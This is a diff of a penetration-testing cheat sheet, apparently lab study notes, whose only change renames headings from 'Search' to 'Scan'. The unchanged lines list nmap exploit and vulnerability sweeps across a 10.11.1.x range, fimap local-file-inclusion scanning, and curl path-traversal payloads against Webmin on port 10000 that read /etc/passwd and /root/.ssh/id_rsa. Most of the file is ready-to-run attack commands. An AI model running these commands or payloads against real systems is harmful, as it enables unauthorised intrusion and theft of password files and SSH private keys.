@@ -1,19 +1,19 @@
 # Goals
-* Search vulnerabilities from open ports and public services
+* Scan vulnerabilities from open ports and public services
 
-## Search all exploits
+## Scan all exploits
 * nmap -v --script exploit -Pn 10.11.1.1-254 -oG exploit-sweep.txt
 * nmap -Pn -n -sV --script vuln victim_ip ===> Read the OS version, too.
 
-## Search SMB vulnerabilities
+## Scan SMB vulnerabilities
 * nmap -p 139,445 -script=*vuln* victim_ip
 
-## Search LFI for PHP
+## Scan LFI for PHP
 * git clone https://github.com/kurobeats/fimap
 * `./fimap.py -H -u 'http://10.11.1.71' -d 3 -w /tmp/urllist`
 * `./fimap.py -m -l /tmp/urllist`
 
-## Search LFI for webmin
+## Scan LFI for webmin
 * 5 times: `curl http://victim_ip:10000/unauthenticated/..%01/..%01/..%01/..%01/..%01/etc/passwd`
 
 * 40 times: `curl http://victim_ip:10000//unauthenticated/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/etc/passwd`
@@ -24,7 +24,7 @@
 
 * `curl http://victim_ip:10000//unauthenticated/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/root/.ssh/id_rsa`
 
-## Search RFI
+## Scan RFI
 * nmap -Pn -n -sV -p80  --script http-rfi-spider.nse victim_ip  
 
 Ref:
